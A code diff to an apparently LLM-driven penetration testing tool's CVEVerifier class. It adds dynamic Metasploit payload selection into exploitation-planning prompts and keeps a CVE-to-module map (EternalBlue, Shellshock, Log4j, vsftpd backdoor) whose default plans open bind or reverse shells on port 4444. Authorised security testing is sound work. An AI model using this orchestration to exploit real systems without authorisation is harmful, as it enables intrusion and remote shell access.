@@ -319,6 +319,7 @@ class CVEVerifier:
 
         # 2. Search Metasploit for modules (if not in cache)
         msf_context = ""
+        modules = []  # Initialize modules list
         try:
             msf_tool = self.tool_executor.get_tool("metasploit_exploit")
             if msf_tool:
@@ -344,6 +345,12 @@ class CVEVerifier:
         if msf_context:
             prompt += msf_context
             prompt += "\n\nIMPORTANT: Prefer using one of the Available Metasploit Modules listed above if relevant."
+
+        # Add dynamic payload information for the LLM
+        if modules:
+            payload_context = self._get_payload_context_for_llm(modules)
+            if payload_context:
+                prompt += payload_context
 
         try:
             response_str = self.llm_manager.call_with_rag(
@@ -1692,7 +1699,7 @@ class CVEVerifier:
         """
         Generate an exploitation plan for a confirmed vulnerability.
         Uses available Metasploit modules, confirmation evidence, and
-        known CVE-to-module mappings for reliable exploitation.
+        dynamic payload selection for reliable exploitation.
         """
         try:
             # Check for known CVE-to-module mappings first (dynamic fallback)
@@ -1703,10 +1710,17 @@ class CVEVerifier:
                     f"Using known module mapping for {cve.cve_id}: {known_module.get('name')}"
                 )
 
+            # Get dynamic payload information for the LLM
+            payload_context = self._get_payload_context_for_llm(available_modules)
+
             # Use the prompt template for exploitation planning
             prompt = PromptTemplates.plan_exploitation_after_confirmation(
                 cve, available_modules, confirmation_evidence
             )
+
+            # Append dynamic payload information to prompt
+            if payload_context:
+                prompt += payload_context
 
             response_str = self.llm_manager.call_with_rag(
                 prompt=prompt,
@@ -1742,90 +1756,118 @@ class CVEVerifier:
                 return self._create_default_exploit_plan(cve, known_module)
             return None
 
+    def _get_payload_context_for_llm(self, available_modules: List[Dict]) -> str:
+        """
+        Get dynamic payload information for LLM consumption.
+
+        Queries Metasploit for compatible payloads for each module and
+        formats the information for the LLM prompt.
+        """
+        payload_context = ""
+
+        try:
+            msf_tool = self.tool_executor.get_tool("metasploit_exploit")
+            if not msf_tool or not hasattr(msf_tool, "get_payload_info_for_llm"):
+                return ""
+
+            for mod in available_modules[:3]:  # Limit to top 3 modules
+                mod_name = mod.get("name", mod.get("fullname", ""))
+                if not mod_name:
+                    continue
+
+                try:
+                    payload_info = msf_tool.get_payload_info_for_llm(mod_name)
+                    if payload_info:
+                        payload_context += f"\n\nCOMPATIBLE PAYLOADS FOR {mod_name}:\n"
+                        payload_context += f"Recommended: {payload_info.get('recommended_payload', 'cmd/unix/bind_perl')}\n"
+                        compatible = payload_info.get("compatible_payloads", [])
+                        if compatible:
+                            payload_context += f"Compatible payloads: {', '.join(compatible[:5])}\n"
+                        payload_context += f"Selection reason: {payload_info.get('selection_reason', 'Dynamic selection')}\n"
+                        payload_context += f"Usage: {payload_info.get('usage_hint', '')}\n"
+                except Exception as e:
+                    self.logger.debug(f"Failed to get payload info for {mod_name}: {e}")
+                    continue
+
+        except Exception as e:
+            self.logger.debug(f"Failed to get payload context: {e}")
+
+        return payload_context
+
     def _get_known_module_for_cve(self, cve: CVECandidate) -> Optional[Dict]:
         """
         Get known Metasploit module mapping for common CVEs.
         This provides dynamic fallback when module search fails.
+
+        Note: Payloads are no longer hardcoded here. The PayloadManager
+        dynamically selects appropriate payloads based on module compatibility.
         """
         # Common CVE to Metasploit module mappings
-        # These are well-known, reliable mappings for popular vulnerabilities
+        # Payloads are dynamically selected by PayloadManager
         cve_module_map = {
             # IRC vulnerabilities
             "CVE-2010-2075": {
                 "name": "exploit/unix/irc/unreal_ircd_3281_backdoor",
                 "description": "UnrealIRCd 3.2.8.1 Backdoor Command Execution",
-                "payload": "cmd/unix/bind_perl",
             },
             # FTP vulnerabilities
             "CVE-2011-2523": {
                 "name": "exploit/unix/ftp/vsftpd_234_backdoor",
                 "description": "VSFTPD v2.3.4 Backdoor Command Execution",
-                "payload": "cmd/unix/interact",
             },
             # Samba vulnerabilities
             "CVE-2007-2447": {
                 "name": "exploit/multi/samba/usermap_script",
                 "description": "Samba usermap_script() Command Execution",
-                "payload": "cmd/unix/bind_netcat",
             },
             # SSH/OpenSSL vulnerabilities
             "CVE-2008-0166": {
                 "name": "exploit/multi/ssh/sshexec",
                 "description": "SSH User Code Execution (for weak key exploitation)",
-                "payload": "cmd/unix/bind_perl",
                 "note": "Requires weak key from Debian OpenSSL vulnerability",
             },
             # Web vulnerabilities
             "CVE-2014-6271": {
                 "name": "exploit/multi/http/apache_mod_cgi_bash_env",
                 "description": "Apache mod_cgi Bash Environment Variable Injection (Shellshock)",
-                "payload": "cmd/unix/reverse_bash",
             },
             "CVE-2017-5638": {
                 "name": "exploit/multi/http/struts2_content_type_ognl",
                 "description": "Apache Struts Jakarta Multipart Parser OGNL Injection",
-                "payload": "cmd/unix/bind_perl",
             },
             # SMB vulnerabilities
             "CVE-2017-0144": {
                 "name": "exploit/windows/smb/ms17_010_eternalblue",
                 "description": "MS17-010 EternalBlue SMB Remote Windows Kernel Pool Corruption",
-                "payload": "windows/x64/meterpreter/bind_tcp",
             },
             "CVE-2008-4250": {
                 "name": "exploit/windows/smb/ms08_067_netapi",
                 "description": "MS08-067 Microsoft Server Service Relative Path Stack Corruption",
-                "payload": "windows/meterpreter/bind_tcp",
             },
             # Java/Log4j vulnerabilities
             "CVE-2021-44228": {
                 "name": "exploit/multi/http/log4j_jndi_injection",
                 "description": "Log4j JNDI Injection RCE",
-                "payload": "java/meterpreter/bind_tcp",
             },
             # Distcc
             "CVE-2004-2687": {
                 "name": "exploit/unix/misc/distcc_exec",
                 "description": "DistCC Daemon Command Execution",
-                "payload": "cmd/unix/bind_perl",
             },
             # PostgreSQL
             "CVE-2019-9193": {
                 "name": "exploit/multi/postgres/postgres_copy_from_program_cmd_exec",
                 "description": "PostgreSQL COPY FROM PROGRAM Command Execution",
-                "payload": "cmd/unix/bind_perl",
             },
             # Tomcat
             "CVE-2017-12617": {
                 "name": "exploit/multi/http/tomcat_jsp_upload_bypass",
                 "description": "Tomcat JSP Upload Bypass RCE",
-                "payload": "java/meterpreter/bind_tcp",
             },
             # R services
             "CVE-1999-0651": {
-                "name": "exploit/unix/misc/distcc_exec",  # Similar to distcc
+                "name": "exploit/unix/misc/distcc_exec",
                 "description": "Remote Shell Services Exploitation",
-                "payload": "cmd/unix/bind_perl",
                 "note": "rsh/rlogin services - may require credential guessing",
             },
         }
@@ -1834,14 +1876,33 @@ class CVEVerifier:
         return cve_module_map.get(cve_id)
 
     def _create_default_exploit_plan(self, cve: CVECandidate, module_info: Dict) -> dict:
-        """Create a default exploitation plan from known module info."""
+        """
+        Create a default exploitation plan from known module info.
+        Payload is dynamically selected by PayloadManager.
+        """
+        module_name = module_info.get("name", "")
+
+        # Get dynamic payload from PayloadManager
+        payload = "cmd/unix/bind_perl"  # Default fallback
+        try:
+            msf_tool = self.tool_executor.get_tool("metasploit_exploit")
+            if msf_tool and hasattr(msf_tool, "payload_manager"):
+                result = msf_tool.payload_manager.select_best_payload(module_name)
+                if result.selected_payload:
+                    payload = result.selected_payload
+                    self.logger.info(
+                        f"Dynamically selected payload '{payload}' for {module_name}"
+                    )
+        except Exception as e:
+            self.logger.debug(f"Failed to get dynamic payload: {e}")
+
         return {
             "tool": "metasploit_exploit",
             "params": {
-                "module": module_info.get("name"),
+                "module": module_name,
                 "target": cve.target,
                 "port": cve.port,
-                "payload": module_info.get("payload", "cmd/unix/bind_perl"),
+                "payload": payload,
                 "lport": 4444,
             },
             "rationale": f"Using known module mapping: {module_info.get('description', 'Known exploit')}",
